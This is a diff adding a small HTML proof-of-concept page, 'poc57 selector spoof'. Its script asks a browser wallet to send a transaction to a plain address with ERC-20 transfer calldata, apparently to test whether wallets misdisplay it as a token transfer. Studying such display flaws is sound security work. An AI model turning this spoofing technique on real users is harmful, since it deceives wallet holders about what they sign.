@@ -1,0 +1,21 @@
+<!doctype html><meta charset="utf-8"><title>poc57 selector spoof</title>
+<body style="font:14px monospace;background:#111;color:#0f0;padding:10px">
+<div id="o">to = EOA 0x4444, data = transfer(0x4444, 1000000)</div>
+<button id="b1" style="font:16px monospace;padding:10px;margin:6px">Send spoofed transfer</button>
+<script>
+const o=document.getElementById("o");
+const USDC="0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const to="4444444444444444444444444444444444444444";
+const amt=(1000000).toString(16).padStart(64,"0");
+const data="0xa9059cbb"+"000000000000000000000000"+to+amt;
+async function prov(){for(let i=0;i<40;i++){if(window.ethereum)return window.ethereum;await new Promise(r=>setTimeout(r,250));}throw new Error("no provider");}
+document.getElementById("b1").onclick=async()=>{
+ try{
+  const eth=await prov();
+  const acc=await eth.request({method:"eth_requestAccounts"});
+  o.textContent="from="+acc[0]+"\nto=0x4444… (EOA) data="+data.slice(0,10)+"…";
+  const h=await eth.request({method:"eth_sendTransaction",params:[{from:acc[0],to:"0x4444444444444444444444444444444444444444",value:"0x0",data}]});
+  o.textContent+="\nhash="+h;
+ }catch(e){o.textContent+="\nERR "+e.message;}
+};
+</script>
